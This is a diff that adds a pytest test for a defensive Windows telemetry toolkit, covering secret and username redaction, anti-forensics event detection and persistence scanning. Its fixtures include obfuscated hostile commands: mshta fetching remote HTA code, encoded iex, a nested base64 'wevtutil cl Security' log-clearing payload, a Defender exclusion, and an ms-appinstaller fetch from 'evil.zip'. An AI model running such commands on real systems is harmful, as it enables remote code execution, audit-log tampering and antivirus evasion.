@@ -551,3 +551,83 @@ def test_defender_event_ids_wmi_persistence_nested_ps_and_env_collector_privacy(
     assert "198.51.100.88" not in proc["decoded_payload"]
     assert "[REDACTED-IP]" in proc["decoded_payload"]
 
+
+def test_cycle_238_privacy_env_events_4719_deobfuscated_autorun_tasks_and_process():
+    import base64
+    from sysadmin_telemetry.tools import env_diagnostic_collector as edc
+    from sysadmin_telemetry.tools._privacy import sanitize_command_string
+    from sysadmin_telemetry.tools.autorun_persistence_guard import execute_autorun_persistence_guard
+    from sysadmin_telemetry.tools.event_log_auditor import execute_event_log_auditor
+    from sysadmin_telemetry.tools.process_sentinel import execute_process_sentinel
+    from sysadmin_telemetry.tools.scheduled_task_inspector import execute_scheduled_task_inspector
+
+    # 1. Privacy fixes: dot-extension IPv4 redaction, 5-octet preservation, private_key, 12-char AQ/SG, ';' & <USER>
+    raw = (
+        r"[--private-key priv_99] auth=AQ.Abcdef123456 sg=SG.Abcdef123456 log=evt_203.0.113.5.log "
+        r"oid=1.2.3.4.5 PATH=C:\Users\abdelrahman\bin;C:\Users\<USER>\ok;/home/abdelrahman/bin;/home/<USER>/ok"
+    )
+    cleaned = sanitize_command_string(raw)
+    assert sanitize_command_string(cleaned) == cleaned
+    for leaked in ("priv_99", "AQ.Abcdef123456", "SG.Abcdef123456", "203.0.113.5", "abdelrahman"):
+        assert leaked not in cleaned
+    assert r"[--private-key [REDACTED-SECRET]]" in cleaned
+    assert "[REDACTED-IP].log" in cleaned
+    assert "oid=1.2.3.4.5" in cleaned
+    assert r"C:\Users\[REDACTED-USER]\bin;C:\Users\<USER>\ok" in cleaned
+    assert "/home/[REDACTED-USER]/bin;/home/<USER>/ok" in cleaned
+
+    # 2. Env collector masks 12-char AQ/SG secrets and semicolon PATH segments
+    assert edc.redact_sensitive_value("CUSTOM_VAR", "AQ.Abcdef123456") == "********"
+    path_val = edc.redact_sensitive_value("PATH", r"C:\Users\abdelrahman\tools;C:\Users\Public")
+    assert r"C:\Users\[REDACTED-USER]\tools;C:\Users\Public" == path_val
+
+    # 3. Event log auditor rejects boolean max_events and catches 4719/4722/4756
+    with pytest.raises(ValueError, match="max_events"):
+        execute_event_log_auditor(log_name="Security", max_events=True, events_override=[])
+    ev_res = execute_event_log_auditor(
+        log_name="Security",
+        events_override=[
+            {"Event ID": "4719", "Level": "Information", "Source": "Security", "Date": "2026-12-07"},
+            {"Event ID": "4722", "Level": "Information", "Source": "Security", "Date": "2026-12-07"},
+            {"Event ID": "4756", "Level": "Information", "Source": "Security", "Date": "2026-12-07"},
+        ],
+    )
+    assert ev_res["anti_forensics_count"] == 3
+    notes = " ".join(e["security_note"] for e in ev_res["anti_forensics_events"])
+    for code in ("Event 4719", "Event 4722", "Event 4756"):
+        assert code in notes
+
+    # 4. Autorun guard & scheduled task inspector catch caret/backtick obfuscated LOLBin & 3-stage encoded payloads
+    auto_obf = execute_autorun_persistence_guard(
+        registry_override=[
+            {"hive": "HKCU_Run", "name": "Carets", "command": r"cmd /c m^s^h^t^a https://198.51.100.22/a.hta"},
+            {"hive": "HKLM_Run", "name": "Ticks", "command": "powershell i`e`x (FromBase64String('QQ=='))"},
+        ],
+        startup_override=[],
+    )
+    assert auto_obf["flagged_suspicious_count"] == 2
+    assert all("198.51.100.22" not in f["entry"]["command"] for f in auto_obf["flagged_entries"])
+
+    s3 = base64.b64encode("wevtutil cl Security".encode("utf-16-le")).decode("ascii")
+    s2 = base64.b64encode(f"powershell -enc {s3}".encode("utf-16-le")).decode("ascii")
+    s1 = base64.b64encode(f"powershell -enc {s2}".encode("utf-16-le")).decode("ascii")
+    task_res = execute_scheduled_task_inspector(
+        tasks_override=[
+            {"name": "\\Custom\\Nested", "action": f"cmd /c p^o^w^e^r^s^h^e^l^l -e {s1}", "status": "Ready", "next_run": "N/A"},
+        ]
+    )
+    assert task_res["suspicious_count"] == 1
+    assert "wevtutil cl Security" in (task_res["suspicious_tasks"][0].get("decoded_payload") or "")
+    assert "audit defense tamper" in task_res["suspicious_tasks"][0]["reason"].lower()
+
+    # 5. Process sentinel flags new defense evasion indicators (lsass, ms-appinstaller:, add-mppreference)
+    ps_res = execute_process_sentinel(
+        processes_override=[
+            {"image": "powershell.exe", "pid": 9001, "mem_mb": 20.0, "command_line": "Add-MpPreference -ExclusionPath C:/Users/abdelrahman"},
+            {"image": "cmd.exe", "pid": 9002, "mem_mb": 10.0, "command_line": "start ms-appinstaller:?source=https://evil.zip/x.msix"},
+        ]
+    )
+    assert ps_res["anomalous_count"] == 2
+    assert "abdelrahman" not in ps_res["anomalous_processes"][0]["command_line"]
+
+
